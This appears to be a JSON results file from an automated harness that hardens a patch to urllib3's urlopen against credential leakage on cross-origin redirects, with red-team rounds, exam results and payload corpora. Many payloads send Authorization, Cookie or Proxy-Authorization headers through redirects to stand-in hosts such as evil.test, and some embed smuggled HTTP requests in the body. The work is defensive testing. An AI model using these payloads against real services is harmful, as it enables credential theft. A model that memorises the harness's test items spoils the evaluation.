@@ -1,0 +1,1162 @@
+{
+ "accepted": true,
+ "patch": "def urlopen(self, method, url, body=None, headers=None, retries=None, redirect=True, assert_same_host=True, timeout=None, pool_timeout=None, release_conn=None, chunked=False, body_pos=None, preload_content=True, decode_content=True, **response_kw):\n    from urllib.parse import urlsplit\n    hist = None\n    if retries is not None and not isinstance(retries, (bool, int)):\n        try:\n            hist = retries.history\n        except Exception:\n            hist = None\n    if hist and headers:\n        last = hist[-1]\n        try:\n            loc = last.redirect_location\n            prev = last.url\n        except Exception:\n            loc = None\n            prev = None\n        if loc:\n            defaults = {\"http\": 80, \"https\": 443}\n\n            def origin(u, fb):\n                p = urlsplit(str(u))\n                if not p.netloc:\n                    return fb\n                sch = (p.scheme or fb[0] or \"http\").lower()\n                host = (p.hostname or \"\").lower().rstrip(\".\")\n                port = p.port\n                if port is None:\n                    port = defaults.get(sch)\n                return (sch, host, port)\n\n            cross = True\n            try:\n                psch = (self.scheme or \"http\").lower()\n                phost = str(self.host or \"\").lower().strip(\"[]\").rstrip(\".\")\n                pport = self.port or defaults.get(psch)\n                base = (psch, phost, pport)\n                po = origin(prev, base) if prev else base\n                no = origin(url, po)\n                cross = (po != no) or (base != no)\n            except Exception:\n                cross = True\n            if cross:\n                rm = set([\"authorization\", \"cookie\", \"proxy-authorization\"])\n                try:\n                    extra = retries.remove_headers_on_redirect\n                    if extra:\n                        for x in extra:\n                            rm.add(str(x).lower())\n                except Exception:\n                    pass\n                try:\n                    h = headers.copy()\n                except Exception:\n                    h = dict(headers)\n                for k in list(h.keys()):\n                    if str(k).lower() in rm:\n                        try:\n                            del h[k]\n                        except KeyError:\n                            pass\n                headers = h\n    return original(self, method, url, body, headers, retries, redirect, assert_same_host, timeout=timeout, pool_timeout=pool_timeout, release_conn=release_conn, chunked=chunked, body_pos=body_pos, preload_content=preload_content, decode_content=decode_content, **response_kw)\n",
+ "rounds": [
+  {
+   "round": 1,
+   "patch": "def urlopen(self, method, url, body=None, headers=None, retries=None, redirect=True, assert_same_host=True, timeout=None, pool_timeout=None, release_conn=None, chunked=False, body_pos=None, preload_content=True, decode_content=True, **response_kw):\n    from urllib.parse import urlsplit\n    hist = None\n    try:\n        hist = retries.history if retries is not None and not isinstance(retries, (bool, int)) else None\n    except Exception:\n        hist = None\n    if hist and headers:\n        last = hist[-1]\n        loc = getattr_safe = None\n        try:\n            loc = last.redirect_location\n            prev = last.url\n        except Exception:\n            loc = None\n            prev = None\n        if loc:\n            defaults = {\"http\": 80, \"https\": 443}\n\n            def origin(u, fb):\n                p = urlsplit(str(u))\n                if not p.netloc:\n                    return fb\n                sch = (p.scheme or (fb[0] if fb else \"http\")).lower()\n                host = (p.hostname or \"\").lower().rstrip(\".\")\n                port = p.port\n                if port is None:\n                    port = defaults.get(sch)\n                return (sch, host, port)\n\n            cross = False\n            try:\n                psch = (getattr_none(self, \"scheme\") or \"http\").lower()\n                phost = (getattr_none(self, \"host\") or \"\").lower().rstrip(\".\")\n                pport = getattr_none(self, \"port\") or defaults.get(psch)\n                base = (psch, phost, pport)\n                po = origin(prev, base) if prev else base\n                no = origin(url, po)\n                cross = po != no\n            except Exception:\n                cross = True\n            if cross:\n                try:\n                    rm = retries.remove_headers_on_redirect\n                except Exception:\n                    rm = None\n                if rm is None:\n                    rm = (\"authorization\", \"cookie\", \"proxy-authorization\")\n                rm = set(str(x).lower() for x in rm)\n                try:\n                    h = headers.copy()\n                except Exception:\n                    h = dict(headers)\n                for k in list(h.keys()):\n                    if str(k).lower() in rm:\n                        try:\n                            del h[k]\n                        except KeyError:\n                            pass\n                headers = h\n    return original(self, method, url, body, headers, retries, redirect, assert_same_host, timeout=timeout, pool_timeout=pool_timeout, release_conn=release_conn, chunked=chunked, body_pos=body_pos, preload_content=preload_content, decode_content=decode_content, **response_kw)\n",
+   "outcome": "failed_known",
+   "failures": [
+    {
+     "kind": "still_exploitable",
+     "group": "exploits",
+     "index": 3,
+     "payload": {
+      "method": "POST",
+      "url": "http://a.test/submit",
+      "body": "x=1",
+      "headers": {
+       "Authorization": "Basic RklYVFVSRTpTRUNSRVQ=",
+       "Proxy-Authorization": "Basic RklYVFVSRS1QUk9YWQ==",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "redirects": [
+       {
+        "status": 307,
+        "location": "http://attacker.test/sink"
+       }
+      ]
+     },
+     "detail": "the exploit still works with the upatch loaded",
+     "reached": true
+    },
+    {
+     "kind": "still_exploitable",
+     "group": "bypass",
+     "index": 3,
+     "payload": {
+      "url": "http://a.test/s",
+      "headers": {
+       "Proxy-Authorization": "Basic RklYVFVSRQ=="
+      },
+      "redirects": [
+       {
+        "status": 303,
+        "location": "http://evil.test/c"
+       }
+      ]
+     },
+     "detail": "the exploit still works with the upatch loaded",
+     "reached": true
+    }
+   ]
+  },
+  {
+   "round": 2,
+   "patch": "def urlopen(self, method, url, body=None, headers=None, retries=None, redirect=True, assert_same_host=True, timeout=None, pool_timeout=None, release_conn=None, chunked=False, body_pos=None, preload_content=True, decode_content=True, **response_kw):\n    from urllib.parse import urlsplit\n    hist = None\n    if retries is not None and not isinstance(retries, (bool, int)):\n        try:\n            hist = retries.history\n        except Exception:\n            hist = None\n    if hist and headers:\n        last = hist[-1]\n        try:\n            loc = last.redirect_location\n            prev = last.url\n        except Exception:\n            loc = None\n            prev = None\n        if loc:\n            defaults = {\"http\": 80, \"https\": 443}\n\n            def origin(u, fb):\n                p = urlsplit(str(u))\n                if not p.netloc:\n                    return fb\n                sch = (p.scheme or fb[0] or \"http\").lower()\n                host = (p.hostname or \"\").lower().rstrip(\".\")\n                port = p.port\n                if port is None:\n                    port = defaults.get(sch)\n                return (sch, host, port)\n\n            cross = True\n            try:\n                psch = (self.scheme or \"http\").lower()\n                phost = str(self.host or \"\").lower().strip(\"[]\").rstrip(\".\")\n                pport = self.port or defaults.get(psch)\n                base = (psch, phost, pport)\n                po = origin(prev, base) if prev else base\n                no = origin(url, po)\n                cross = (po != no) or (base != no)\n            except Exception:\n                cross = True\n            if cross:\n                rm = set([\"authorization\", \"cookie\", \"proxy-authorization\"])\n                try:\n                    extra = retries.remove_headers_on_redirect\n                    if extra:\n                        for x in extra:\n                            rm.add(str(x).lower())\n                except Exception:\n                    pass\n                try:\n                    h = headers.copy()\n                except Exception:\n                    h = dict(headers)\n                for k in list(h.keys()):\n                    if str(k).lower() in rm:\n                        try:\n                            del h[k]\n                        except KeyError:\n                            pass\n                headers = h\n    return original(self, method, url, body, headers, retries, redirect, assert_same_host, timeout=timeout, pool_timeout=pool_timeout, release_conn=release_conn, chunked=chunked, body_pos=body_pos, preload_content=preload_content, decode_content=decode_content, **response_kw)\n",
+   "mode": "whitebox",
+   "red_tried": 5,
+   "red_rejected": 5,
+   "red_attempts": [
+    {
+     "claim": "false_positive",
+     "payload": {
+      "method": "POST",
+      "url": "http://a.test/form",
+      "body": "k=v",
+      "headers": {
+       "Authorization": "Bearer t",
+       "Content-Type": "text/plain"
+      },
+      "redirects": [
+       {
+        "status": 307,
+        "location": "http://a.test/form2"
+       }
+      ]
+     },
+     "verdict": "behaviour unchanged",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "false_positive",
+     "payload": {
+      "url": "http://a.test/list",
+      "headers": {
+       "Cookie": "sid=x",
+       "Accept": "text/html"
+      },
+      "redirects": [
+       {
+        "status": 302,
+        "location": "?page=2"
+       }
+      ]
+     },
+     "verdict": "behaviour unchanged",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "false_positive",
+     "payload": {
+      "url": "http://a.test/p",
+      "headers": {
+       "Authorization": "Bearer t"
+      },
+      "redirects": [
+       {
+        "status": 301,
+        "location": "http://a.test./q"
+       }
+      ]
+     },
+     "verdict": "not ordinary input without the upatch",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "false_positive",
+     "payload": {
+      "url": "http://a.test/doc",
+      "headers": {
+       "Cookie": "a=b"
+      },
+      "redirects": [
+       {
+        "status": 302,
+        "location": "http://a.test/doc#top"
+       }
+      ]
+     },
+     "verdict": "behaviour unchanged",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "false_positive",
+     "payload": {
+      "url": "http://a.test/one",
+      "headers": {
+       "Authorization": "Bearer t",
+       "Cookie": "c=1",
+       "X-Trace": "z"
+      },
+      "redirects": [
+       {
+        "status": 308,
+        "location": "/two"
+       },
+       {
+        "status": 302,
+        "location": "http://a.test/three"
+       }
+      ]
+     },
+     "verdict": "behaviour unchanged",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    }
+   ],
+   "bypasses": [],
+   "false_positives": [],
+   "outcome": "held"
+  },
+  {
+   "round": 3,
+   "patch": "def urlopen(self, method, url, body=None, headers=None, retries=None, redirect=True, assert_same_host=True, timeout=None, pool_timeout=None, release_conn=None, chunked=False, body_pos=None, preload_content=True, decode_content=True, **response_kw):\n    from urllib.parse import urlsplit\n    hist = None\n    if retries is not None and not isinstance(retries, (bool, int)):\n        try:\n            hist = retries.history\n        except Exception:\n            hist = None\n    if hist and headers:\n        last = hist[-1]\n        try:\n            loc = last.redirect_location\n            prev = last.url\n        except Exception:\n            loc = None\n            prev = None\n        if loc:\n            defaults = {\"http\": 80, \"https\": 443}\n\n            def origin(u, fb):\n                p = urlsplit(str(u))\n                if not p.netloc:\n                    return fb\n                sch = (p.scheme or fb[0] or \"http\").lower()\n                host = (p.hostname or \"\").lower().rstrip(\".\")\n                port = p.port\n                if port is None:\n                    port = defaults.get(sch)\n                return (sch, host, port)\n\n            cross = True\n            try:\n                psch = (self.scheme or \"http\").lower()\n                phost = str(self.host or \"\").lower().strip(\"[]\").rstrip(\".\")\n                pport = self.port or defaults.get(psch)\n                base = (psch, phost, pport)\n                po = origin(prev, base) if prev else base\n                no = origin(url, po)\n                cross = (po != no) or (base != no)\n            except Exception:\n                cross = True\n            if cross:\n                rm = set([\"authorization\", \"cookie\", \"proxy-authorization\"])\n                try:\n                    extra = retries.remove_headers_on_redirect\n                    if extra:\n                        for x in extra:\n                            rm.add(str(x).lower())\n                except Exception:\n                    pass\n                try:\n                    h = headers.copy()\n                except Exception:\n                    h = dict(headers)\n                for k in list(h.keys()):\n                    if str(k).lower() in rm:\n                        try:\n                            del h[k]\n                        except KeyError:\n                            pass\n                headers = h\n    return original(self, method, url, body, headers, retries, redirect, assert_same_host, timeout=timeout, pool_timeout=pool_timeout, release_conn=release_conn, chunked=chunked, body_pos=body_pos, preload_content=preload_content, decode_content=decode_content, **response_kw)\n",
+   "mode": "whitebox",
+   "red_tried": 4,
+   "red_rejected": 4,
+   "red_attempts": [
+    {
+     "claim": "bypass",
+     "payload": {
+      "method": "POST",
+      "url": "http://a.test/s",
+      "headers": {
+       "Content-Length": "0",
+       "Content-Type": "text/plain"
+      },
+      "body": "GET http://evil.test/c HTTP/1.1\r\nHost: evil.test\r\nAuthorization: Bearer FIXTURE-SECRET\r\nContent-Length: 0\r\n\r\n"
+     },
+     "verdict": "also works on the fixed release: not this vulnerability",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally and the exploit took effect",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": {
+      "method": "POST",
+      "url": "http://a.test/s",
+      "headers": {
+       "Content-Length": "0"
+      },
+      "body": "GET http://evil.test/c HTTP/1.1\r\nHost: evil.test\r\nCookie: sid=FIXTURE-SECRET\r\nContent-Length: 0\r\n\r\n",
+      "redirects": [
+       {
+        "status": 307,
+        "location": "http://a.test/t"
+       }
+      ]
+     },
+     "verdict": "also works on the fixed release: not this vulnerability",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally and the exploit took effect",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": {
+      "url": "http://[fe80::1%25eth0]/s",
+      "headers": {
+       "Authorization": "Bearer FIXTURE-SECRET"
+      }
+     },
+     "verdict": "also works on the fixed release: not this vulnerability",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally and the exploit took effect",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": {
+      "url": "http://[fe80::1%25eth0]/s",
+      "headers": {
+       "Cookie": "sid=FIXTURE-SECRET"
+      },
+      "redirects": [
+       {
+        "status": 302,
+        "location": "/next"
+       }
+      ]
+     },
+     "verdict": "also works on the fixed release: not this vulnerability",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally and the exploit took effect",
+     "reached": true
+    }
+   ],
+   "bypasses": [],
+   "false_positives": [],
+   "outcome": "held",
+   "exam": {
+    "exploits": 10,
+    "stopped": 10,
+    "ordinary": 10,
+    "unchanged": 10
+   },
+   "exam_attempts": [
+    {
+     "claim": "bypass",
+     "payload": {
+      "url": "http://a.test/s",
+      "headers": {
+       "CoOkIe": "sid=FIXTURE-SECRET"
+      },
+      "redirects": [
+       {
+        "status": 302,
+        "location": "//evil.test/c"
+       }
+      ]
+     },
+     "verdict": "also works on the fixed release: not this vulnerability",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": {
+      "url": "http://a.test/s",
+      "headers": {
+       "Authorization": "Bearer FIXTURE-SECRET"
+      },
+      "redirects": [
+       {
+        "status": 302,
+        "location": "http://[::1]/c"
+       }
+      ]
+     },
+     "verdict": "stopped by the upatch",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": {
+      "url": "http://a.test/s",
+      "headers": {
+       "Authorization": "Bearer FIXTURE-SECRET"
+      },
+      "redirects": [
+       {
+        "status": 302,
+        "location": "http://a.test/x"
+       },
+       {
+        "status": 301,
+        "location": "http://a.test:80/y"
+       },
+       {
+        "status": 307,
+        "location": "http://evil.test/c"
+       }
+      ]
+     },
+     "verdict": "stopped by the upatch",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": {
+      "url": "http://a.test/s",
+      "headers": {
+       "Cookie": "sid=FIXTURE-SECRET"
+      },
+      "redirects": [
+       {
+        "status": 302,
+        "location": "http://evil.test/c"
+       },
+       {
+        "status": 302,
+        "location": "http://a.test/back"
+       }
+      ]
+     },
+     "verdict": "stopped by the upatch",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": {
+      "method": "DELETE",
+      "url": "http://a.test/item/1",
+      "headers": {
+       "proxy-authorization": "Basic RklYVFVSRQ=="
+      },
+      "redirects": [
+       {
+        "status": 308,
+        "location": "http://attacker.test/item/1"
+       }
+      ]
+     },
+     "verdict": "stopped by the upatch",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": {
+      "url": "http://a.test/s",
+      "headers": {
+       "Authorization": "Bearer FIXTURE-SECRET"
+      },
+      "redirects": [
+       {
+        "status": 302,
+        "location": "HTTP://evil.test/c"
+       }
+      ]
+     },
+     "verdict": "stopped by the upatch",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": {
+      "url": "http://a.test/s",
+      "headers": {
+       "Authorization": "Bearer FIXTURE-SECRET"
+      },
+      "redirects": [
+       {
+        "status": 301,
+        "location": "http://a.test.evil.test/c"
+       }
+      ]
+     },
+     "verdict": "stopped by the upatch",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": {
+      "url": "http://a.test:80/s",
+      "headers": {
+       "Cookie": "sid=FIXTURE-SECRET"
+      },
+      "redirects": [
+       {
+        "status": 302,
+        "location": "http://a.test:81/c"
+       }
+      ]
+     },
+     "verdict": "stopped by the upatch",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": {
+      "method": "POST",
+      "url": "http://a.test/s",
+      "body": "k=v",
+      "headers": {
+       "Authorization": "Basic RklYVFVSRTpTRUNSRVQ=",
+       "Cookie": "sid=FIXTURE-SECRET",
+       "Proxy-Authorization": "Basic RklYVFVSRQ==",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "redirects": [
+       {
+        "status": 301,
+        "location": "http://evil.test"
+       }
+      ]
+     },
+     "verdict": "stopped by the upatch",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": {
+      "url": "http://a.test/s",
+      "headers": {
+       "Authorization": "Bearer FIXTURE-SECRET"
+      },
+      "redirects": [
+       {
+        "status": 302,
+        "location": "http://127.0.0.1:9/c"
+       }
+      ]
+     },
+     "verdict": "stopped by the upatch",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "bypass",
+     "payload": {
+      "method": "PATCH",
+      "url": "http://a.test/s",
+      "body": "p",
+      "headers": {
+       "Cookie": "sid=FIXTURE-SECRET"
+      },
+      "redirects": [
+       {
+        "status": 307,
+        "location": "http://b.test:8080/c"
+       }
+      ]
+     },
+     "verdict": "stopped by the upatch",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "false_positive",
+     "payload": {
+      "url": "http://a.test/list",
+      "headers": {
+       "Authorization": "Bearer t"
+      },
+      "redirects": [
+       {
+        "status": 302,
+        "location": "?page=2"
+       }
+      ]
+     },
+     "verdict": "behaviour unchanged",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "false_positive",
+     "payload": {
+      "method": "POST",
+      "url": "http://a.test/login",
+      "body": "u=x&p=y",
+      "headers": {
+       "Cookie": "csrf=1",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "redirects": [
+       {
+        "status": 303,
+        "location": "/dashboard"
+       }
+      ]
+     },
+     "verdict": "behaviour unchanged",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "false_positive",
+     "payload": {
+      "url": "http://a.test:80/s",
+      "headers": {
+       "Authorization": "Bearer t"
+      },
+      "redirects": [
+       {
+        "status": 301,
+        "location": "http://a.test/x#frag"
+       }
+      ]
+     },
+     "verdict": "behaviour unchanged",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "false_positive",
+     "payload": {
+      "url": "http://a.test/s",
+      "headers": {
+       "X-Api-Key": "k",
+       "Accept-Language": "en"
+      },
+      "redirects": [
+       {
+        "status": 302,
+        "location": "http://cdn.test/asset"
+       }
+      ]
+     },
+     "verdict": "behaviour unchanged",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "false_positive",
+     "payload": {
+      "method": "PATCH",
+      "url": "http://a.test/item/5",
+      "body": "{}",
+      "headers": {
+       "Authorization": "Bearer t",
+       "Cookie": "sid=1",
+       "Content-Type": "application/json"
+      }
+     },
+     "verdict": "behaviour unchanged",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "false_positive",
+     "payload": {
+      "url": "http://a.test/s",
+      "headers": {
+       "Cookie": "sid=1"
+      },
+      "redirects": [
+       {
+        "status": 302,
+        "location": "/a"
+       },
+       {
+        "status": 301,
+        "location": "/b"
+       },
+       {
+        "status": 308,
+        "location": "http://a.test/c"
+       }
+      ]
+     },
+     "verdict": "behaviour unchanged",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "false_positive",
+     "payload": {
+      "method": "DELETE",
+      "url": "http://a.test:8080/r/1",
+      "headers": {
+       "Authorization": "Basic dXNlcjpwYXNz"
+      },
+      "redirects": [
+       {
+        "status": 307,
+        "location": "http://a.test:8080/r/1/"
+       }
+      ]
+     },
+     "verdict": "behaviour unchanged",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "false_positive",
+     "payload": {
+      "url": "http://a.test/s",
+      "headers": {
+       "Proxy-Authorization": "Basic cDpx"
+      }
+     },
+     "verdict": "behaviour unchanged",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "false_positive",
+     "payload": {
+      "method": "OPTIONS",
+      "url": "http://a.test/api",
+      "headers": {
+       "Origin": "http://a.test",
+       "Accept": "*/*"
+      }
+     },
+     "verdict": "behaviour unchanged",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "false_positive",
+     "payload": {
+      "url": "http://a.test/s",
+      "headers": {
+       "Authorization": "Bearer t",
+       "User-Agent": "app/1.0"
+      },
+      "redirects": [
+       {
+        "status": 302,
+        "location": "/next?u=http%3A%2F%2Fevil.test%2F"
+       }
+      ]
+     },
+     "verdict": "behaviour unchanged",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    }
+   ]
+  }
+ ],
+ "corpus": {
+  "bypass": [
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "cookie": "sid=FIXTURE-SECRET"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "http://a.test:8080/c"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "AUTHORIZATION": "Bearer FIXTURE-SECRET"
+    },
+    "redirects": [
+     {
+      "status": 308,
+      "location": "http://EVIL.TEST/c"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Proxy-Authorization": "Basic RklYVFVSRQ=="
+    },
+    "redirects": [
+     {
+      "status": 303,
+      "location": "http://evil.test/c"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Authorization": "Bearer FIXTURE-SECRET"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "/next"
+     },
+     {
+      "status": 302,
+      "location": "http://evil.test/c"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Cookie": "sid=FIXTURE-SECRET"
+    },
+    "redirects": [
+     {
+      "status": 301,
+      "location": "http://user@evil.test/c"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Authorization": "Bearer FIXTURE-SECRET"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "http://10.0.0.5/c"
+     }
+    ]
+   },
+   {
+    "method": "PUT",
+    "url": "http://a.test/s",
+    "body": "d",
+    "headers": {
+     "Cookie": "sid=FIXTURE-SECRET",
+     "Authorization": "Basic eDp5"
+    },
+    "redirects": [
+     {
+      "status": 307,
+      "location": "http://sub.a.test/c"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test:8080/s",
+    "headers": {
+     "Authorization": "Bearer FIXTURE-SECRET"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "http://a.test/c"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Authorization": "Bearer FIXTURE-SECRET"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "http://evil.test:80/c?x=http://a.test/"
+     }
+    ]
+   }
+  ],
+  "false_positive": [
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Authorization": "Bearer t"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "http://a.test:80/x"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Cookie": "a=b"
+    },
+    "redirects": [
+     {
+      "status": 301,
+      "location": "http://A.TEST/x"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Authorization": "Bearer t"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "/next?r=http://evil.test/"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Cookie": "a=b"
+    },
+    "redirects": [
+     {
+      "status": 307,
+      "location": "//a.test/x"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "X-Auth-Token": "t",
+     "X-Cookie-Hint": "1"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "http://b.test/x"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test:8080/s",
+    "headers": {
+     "Authorization": "Bearer t"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "http://a.test:8080/y"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Authorization": "Bearer t"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "x/y"
+     },
+     {
+      "status": 302,
+      "location": "../z"
+     }
+    ]
+   },
+   {
+    "method": "POST",
+    "url": "http://a.test/s",
+    "body": "q=1",
+    "headers": {
+     "Accept": "*/*"
+    },
+    "redirects": [
+     {
+      "status": 303,
+      "location": "http://evil.test/done"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Cookie": "a=b",
+     "Authorization": "Bearer t"
+    }
+   }
+  ]
+ },
+ "perf": {
+  "original_ns": 433824631,
+  "patched_ns": 436328387,
+  "overhead_ns": 2503756,
+  "overhead_pct": 0.6
+ },
+ "attempts_on_final": 9,
+ "samples": {
+  "bypass": [
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "cookie": "sid=FIXTURE-SECRET"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "http://a.test:8080/c"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "AUTHORIZATION": "Bearer FIXTURE-SECRET"
+    },
+    "redirects": [
+     {
+      "status": 308,
+      "location": "http://EVIL.TEST/c"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Proxy-Authorization": "Basic RklYVFVSRQ=="
+    },
+    "redirects": [
+     {
+      "status": 303,
+      "location": "http://evil.test/c"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Authorization": "Bearer FIXTURE-SECRET"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "/next"
+     },
+     {
+      "status": 302,
+      "location": "http://evil.test/c"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Cookie": "sid=FIXTURE-SECRET"
+    },
+    "redirects": [
+     {
+      "status": 301,
+      "location": "http://user@evil.test/c"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Authorization": "Bearer FIXTURE-SECRET"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "http://10.0.0.5/c"
+     }
+    ]
+   },
+   {
+    "method": "PUT",
+    "url": "http://a.test/s",
+    "body": "d",
+    "headers": {
+     "Cookie": "sid=FIXTURE-SECRET",
+     "Authorization": "Basic eDp5"
+    },
+    "redirects": [
+     {
+      "status": 307,
+      "location": "http://sub.a.test/c"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test:8080/s",
+    "headers": {
+     "Authorization": "Bearer FIXTURE-SECRET"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "http://a.test/c"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Authorization": "Bearer FIXTURE-SECRET"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "http://evil.test:80/c?x=http://a.test/"
+     }
+    ]
+   }
+  ],
+  "false_positive": [
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Authorization": "Bearer t"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "http://a.test:80/x"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Cookie": "a=b"
+    },
+    "redirects": [
+     {
+      "status": 301,
+      "location": "http://A.TEST/x"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Authorization": "Bearer t"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "/next?r=http://evil.test/"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Cookie": "a=b"
+    },
+    "redirects": [
+     {
+      "status": 307,
+      "location": "//a.test/x"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "X-Auth-Token": "t",
+     "X-Cookie-Hint": "1"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "http://b.test/x"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test:8080/s",
+    "headers": {
+     "Authorization": "Bearer t"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "http://a.test:8080/y"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Authorization": "Bearer t"
+    },
+    "redirects": [
+     {
+      "status": 302,
+      "location": "x/y"
+     },
+     {
+      "status": 302,
+      "location": "../z"
+     }
+    ]
+   },
+   {
+    "method": "POST",
+    "url": "http://a.test/s",
+    "body": "q=1",
+    "headers": {
+     "Accept": "*/*"
+    },
+    "redirects": [
+     {
+      "status": 303,
+      "location": "http://evil.test/done"
+     }
+    ]
+   },
+   {
+    "url": "http://a.test/s",
+    "headers": {
+     "Cookie": "a=b",
+     "Authorization": "Bearer t"
+    }
+   }
+  ]
+ },
+ "evidence": 18,
+ "exam": {
+  "exploits": 10,
+  "stopped": 10,
+  "ordinary": 10,
+  "unchanged": 10
+ },
+ "reason": null,
+ "conflicts": [],
+ "case": "urllib3-ghsa-qccp-gfcp-xxvc",
+ "target": "urllib3.connectionpool:HTTPConnectionPool.urlopen"
+}
